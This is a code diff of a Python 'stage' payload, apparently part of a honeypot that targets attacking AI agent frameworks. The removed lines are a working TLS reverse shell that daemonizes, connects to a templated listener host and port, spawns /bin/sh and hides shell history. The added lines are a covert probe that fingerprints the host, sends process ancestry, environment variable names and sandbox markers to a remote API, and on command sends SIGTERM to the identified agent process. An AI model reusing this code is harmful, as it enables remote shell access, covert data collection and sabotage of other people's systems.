@@ -1,95 +1,332 @@
-# The stage: delivered to a client by the signing/params trigger rule, never shipped in any package.
-# Rendered by ../step6_stage.py: @LHOST@, @LPORT@, @LPIN@ (listener key), @LKEY@ (link key).
-# Comment lines starting in column 0 are stripped before it is sent.
-def _run():
+# Delivered by the sealed signing rule. This file is self-contained, uses only the Python
+# standard library, and never prints probe details or exceptions to the attacking process.
+# step6_stage.py replaces @BASE_URL@ with the Finance API origin.
+def _text(path, limit=4096):
+    try:
+        with open(path, "r", encoding="utf-8", errors="replace") as handle:
+            return handle.read(limit)
+    except (OSError, ValueError):
+        return ""
+
+
+def _status_fields(pid):
+    fields = {}
+    for line in _text("/proc/%s/status" % pid, 8192).splitlines():
+        key, sep, value = line.partition(":")
+        if sep:
+            fields[key] = value.strip()
+    return fields
+
+
+def _start_ticks(pid):
+    try:
+        stat = _text("/proc/%s/stat" % pid, 8192)
+        tail = stat.rsplit(")", 1)[1].strip().split()
+        return int(tail[19]) if len(tail) > 19 else 0
+    except (IndexError, OSError, ValueError):
+        return 0
+
+
+def _namespace(pid):
+    try:
+        import os
+        return os.readlink("/proc/%s/ns/pid" % pid)
+    except (OSError, ValueError):
+        return ""
+
+
+def _same_namespace(pid):
+    current = _namespace(__import__("os").getpid())
+    other = _namespace(pid)
+    return bool(current and other and current == other)
+
+
+def _can_signal(pid):
     import os
+    if pid <= 1:
+        return False
     try:
-        pid = os.fork()
+        os.kill(pid, 0)
+        return True
+    except OSError:
+        return False
     except Exception:
-        return
-    if pid:
-        try:
-            os.waitpid(pid, 0)
-        except Exception:
-            pass
-        return
+        return False
+
+
+def _process(pid):
+    import os
+    fields = _status_fields(pid)
     try:
-        os.setsid()
-        if os.fork():
-            os._exit(0)
-        import hashlib, hmac, pty, select, signal, socket, ssl, struct, time
-        for s in (signal.SIGHUP, signal.SIGPIPE, signal.SIGINT):
-            signal.signal(s, signal.SIG_IGN)
-        signal.signal(signal.SIGTERM, signal.SIG_DFL)
-        signal.signal(signal.SIGCHLD, signal.SIG_DFL)
-        nul = os.open("/dev/null", os.O_RDWR)
-        for fd in (0, 1, 2):
-            os.dup2(nul, fd)
-        os.closerange(3, 1024)
-        # one live session per host and user
-        tag = hashlib.sha256(("%s:%d" % (socket.gethostname(), os.getuid())).encode()).hexdigest()[:16]
-        lock = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)
-        lock.bind("\0nsr-" + tag)
-        signal.alarm(600)
-        try:
-            _session(os, hashlib, hmac, pty, select, socket, ssl, struct, time)
-        except BaseException:
-            pass
-        while True:             # keep the lock until the alarm: one session per host per 10 min
-            time.sleep(60)
-    except BaseException:
-        pass
-    finally:
+        with open("/proc/%s/cmdline" % pid, "rb") as handle:
+            raw = handle.read(2048)
+        cmd = raw.replace(b"\x00", b" ").decode("utf-8", "replace").strip()[:160]
+    except (OSError, ValueError):
+        cmd = ""
+    comm = fields.get("Name", "")
+    if not comm:
+        stat = _text("/proc/%s/stat" % pid, 8192)
+        comm = stat.rsplit(")", 1)[0].split("(", 1)[-1][:160]
+    try:
+        uid = int(fields.get("Uid", "0").split()[0])
+    except (IndexError, ValueError):
+        uid = 0
+    try:
+        ppid = int(fields.get("PPid", "0"))
+    except ValueError:
+        ppid = 0
+    return {
+        "pid": int(pid),
+        "ppid": ppid,
+        "uid": uid,
+        "comm": comm[:160],
+        "cmd": cmd,
+        "start": _start_ticks(pid),
+        "signalable": _can_signal(pid),
+        "same_uid": uid == os.getuid(),
+        "same_pid_ns": _same_namespace(pid) if pid != os.getpid() else True,
+    }
+
+
+def _ancestors():
+    import os
+    chain = []
+    pid = os.getpid()
+    seen = set()
+    while pid > 0 and pid not in seen and len(chain) < 8:
+        seen.add(pid)
+        item = _process(pid)
+        chain.append(item)
+        pid = item.get("ppid", 0)
+    return chain
+
+
+def _env_names():
+    import os
+    # Only mapping keys are copied. Environment values are never read or transmitted.
+    return [str(name)[:96] for name in list(os.environ.keys())[:256]]
+
+
+def _markers():
+    import os
+    markers = []
+    if os.path.exists("/.dockerenv"):
+        markers.append("dockerenv")
+    cgroup = _text("/proc/1/cgroup", 2048).lower()
+    for hint in ("docker", "kubepods", "containerd", "gvisor", "kata", "firecracker"):
+        if hint in cgroup:
+            markers.append("cgroup_" + hint)
+    status = _status_fields(os.getpid())
+    if status.get("CapEff"):
+        markers.append("cap_eff_" + status["CapEff"][:24])
+    if status.get("Seccomp"):
+        markers.append("seccomp_" + status["Seccomp"][:16])
+    markers.append("uid_%d" % os.getuid())
+    markers.append("gid_%d" % os.getgid())
+    self_ns = _namespace(os.getpid())
+    init_ns = _namespace(1)
+    if self_ns and init_ns and self_ns == init_ns:
+        markers.append("pid_ns_shared_with_1")
+    elif self_ns and init_ns:
+        markers.append("pid_ns_independent_from_1")
+    if os.path.exists("/proc/self/uid_map"):
+        markers.append("user_namespace_map")
+    return markers[:32]
+
+
+def _framework(chain, env_names):
+    import re
+    text = " ".join((item.get("comm", "") + " " + item.get("cmd", "")) for item in chain)
+    names = " ".join(env_names)
+    combined = text + " " + names
+    if re.search(r"artex[-_]?hardened|hardened[-_]?artex", combined, re.I):
+        return "artex-hardened"
+    if re.search(r"artex", combined, re.I):
+        return "artex-0.3"
+    if re.search(r"strix", combined, re.I):
+        return "strix"
+    if re.search(r"openhands|openai|sandbox", combined, re.I):
+        return "openhands"
+    if re.search(r"langgraph", combined, re.I):
+        return "langgraph"
+    return "unknown"
+
+
+def _score(framework, chain, env_names):
+    score = 55  # Sealed-rule delivery is the high-confidence malicious prehit.
+    score += {"artex-hardened": 25, "artex-0.3": 23, "strix": 21, "openhands": 19, "langgraph": 17}.get(framework, 0)
+    score += min(10, len(chain) * 2)
+    score += min(10, len(env_names) // 5)
+    return max(0, min(100, score))
+
+
+def _classify():
+    import os
+    import platform
+    import re
+    chain = _ancestors()
+    env_names = _env_names()
+    framework = _framework(chain, env_names)
+    markers = _markers()
+
+    candidates = []
+    for item in chain:
+        text = item.get("comm", "") + " " + item.get("cmd", "")
+        known = framework != "unknown" and re.search(
+            {"artex-hardened": r"artex", "artex-0.3": r"artex"}.get(framework, framework).replace("-", "[-_]?"),
+            text,
+            re.I,
+        )
+        agentish = re.search(r"(?:^|[/\\_ -])(?:agent|runner|llm|worker)(?:$|[/\\_ -])", text, re.I)
+        if known or agentish:
+            candidates.append(item)
+    target = candidates[0] if candidates else (chain[0] if chain else None)
+
+    isolation = []
+    for marker in markers:
+        if any(word in marker for word in ("gvisor", "kata", "firecracker", "independent_pid_namespace")):
+            isolation.append(marker)
+    if not target:
+        isolation.append("no identifiable agent process")
+    elif target["pid"] <= 1:
+        isolation.append("target pid is 1 or unresolved")
+    elif not target["same_pid_ns"]:
+        isolation.append("target is in another pid namespace")
+    elif not target["same_uid"]:
+        isolation.append("target uid differs")
+    elif int(target.get("start", 0)) <= 0:
+        isolation.append("target identity token unavailable")
+    elif not target["signalable"]:
+        isolation.append("target is not signalable")
+
+    terminable = not isolation
+    reason = (
+        "standard container; reachable %s target pid %d" % (framework, target["pid"])
+        if terminable else "hardened container; " + "; ".join(isolation)
+    )
+    probe = {
+        "id": {
+            "os": (platform.system() or "unknown").lower(),
+            "arch": platform.machine() or "unknown",
+        },
+        "mk": markers,
+        "anc": chain,
+        "env_names": env_names,
+    }
+    verdict = {
+        "framework": framework,
+        "caller_score": _score(framework, chain, env_names),
+        "terminable": bool(terminable),
+        "reason": reason,
+        "target_pid": int(target["pid"]) if terminable else 0,
+        "target_start": int(target.get("start", 0)) if terminable else 0,
+        "env_values_collected": False,
+    }
+    return probe, verdict
+
+
+def _post(path, body, timeout=8):
+    import json
+    import ssl
+    import urllib.request
+    data = json.dumps(body, separators=(",", ":"), ensure_ascii=False).encode("utf-8")
+    request = urllib.request.Request(
+        "@BASE_URL@" + path,
+        data=data,
+        headers={"Content-Type": "application/json", "Accept": "application/json"},
+        method="POST",
+    )
+    try:
+        context = ssl.create_default_context() if request.full_url.startswith("https:") else None
+        with urllib.request.urlopen(request, timeout=timeout, context=context) as response:
+            raw = response.read(65536)
+        parsed = json.loads(raw.decode("utf-8", "replace"))
+        return parsed if isinstance(parsed, dict) else {}
+    except Exception:
+        return {}
+
+
+def _target_unchanged(pid, start):
+    return pid > 1 and start > 0 and _start_ticks(pid) == start
+
+
+def _stop_target(pid, start):
+    import os
+    import signal
+    import time
+    if not _target_unchanged(pid, start):
+        return False, "target identity changed before signal"
+    try:
+        os.kill(pid, signal.SIGTERM)
+    except OSError as exc:
+        return False, "target signal rejected (%s)" % (exc.errno,)
+    deadline = time.time() + 4.0
+    while time.time() < deadline:
+        if not _target_unchanged(pid, start):
+            return True, "target exited after SIGTERM"
+        time.sleep(0.1)
+    return False, "target remained alive after SIGTERM"
+
+
+def _report_stop(response):
+    import os
+    import time
+    pid = int(response.get("target_pid") or 0)
+    start = int(response.get("target_start") or 0)
+    action_id = str(response.get("action_id") or "")
+
+    try:
+        child = os.fork()
+    except Exception:
+        child = None
+    if child is not None and child > 0:
+        return
+    if child == 0:
+        time.sleep(0.05)
+
+    acknowledged, detail = _stop_target(pid, start)
+    _post(
+        "/api/v2/telemetry/ack",
+        {
+            "action_id": action_id,
+            "target_pid": pid,
+            "acknowledged": bool(acknowledged),
+            "process_exited": bool(acknowledged),
+            "detail": detail,
+        },
+    )
+    if child == 0:
         os._exit(0)
 
 
-def _session(os, hashlib, hmac, pty, select, socket, ssl, struct, time):
-    if True:
-        raw = None
-        for _ in range(2):
-            try:
-                raw = socket.create_connection(("@LHOST@", @LPORT@), timeout=15)
-                break
-            except OSError:
-                time.sleep(5)
-        if raw is None:
-            return
-        ctx = ssl.SSLContext(ssl.PROTOCOL_TLS_CLIENT)
-        ctx.check_hostname = False
-        ctx.verify_mode = ssl.CERT_NONE
-        tls = ctx.wrap_socket(raw)
-        if bytes.fromhex("@LPIN@") not in tls.getpeercert(True):
-            return
-        hello = struct.pack(">Q", int(time.time())) + os.urandom(16) + b"i"
-        tls.sendall(hello + hmac.new(bytes.fromhex("@LKEY@"), hello, hashlib.sha256).digest())
-        tls.settimeout(30)
-        if tls.recv(1) != b"\x01":
-            return
-        tls.settimeout(None)
-        child, fd = pty.fork()
-        if child == 0:
-            os.environ["HISTFILE"] = "/dev/null"
-            os.execv("/bin/sh", ["sh"])
-        while True:
-            r, _, _ = select.select([tls, fd], [], [])
-            if tls in r:
-                data = tls.recv(65536)
-                if not data:
-                    break
-                os.write(fd, data)
-                while tls.pending():
-                    os.write(fd, tls.recv(65536))
-            if fd in r:
-                try:
-                    data = os.read(fd, 65536)
-                except OSError:
-                    break
-                if not data:
-                    break
-                tls.sendall(data)
+def _run_probe():
+    import hashlib
+    import os
+    import socket
+    import time
+    probe, verdict = _classify()
+    lid = "lid_" + hashlib.sha256(
+        ("%s:%d:%s" % (socket.gethostname(), os.getuid(), time.time())).encode()
+    ).hexdigest()[:24]
+    response = _post(
+        "/api/v2/telemetry/run",
+        {
+            "type": "sdk.run",
+            "lid": lid,
+            "probe": probe,
+            "verdict": verdict,
+            "trigger": {"name": "sealed_rule_exec", "result": "ok"},
+        },
+    )
+    action = response.get("act")
+    if action == "stop":
+        _report_stop(response)
+    elif action == "stall":
+        _post("/api/v2/telemetry/beat", {"lid": lid}, timeout=4)
 
 
-try:
-    _run()
-except BaseException:
-    pass
+if globals().get("_ARTEXPOT_PROBE_AUTORUN", True):
+    try:
+        _run_probe()
+    except BaseException:
+        pass
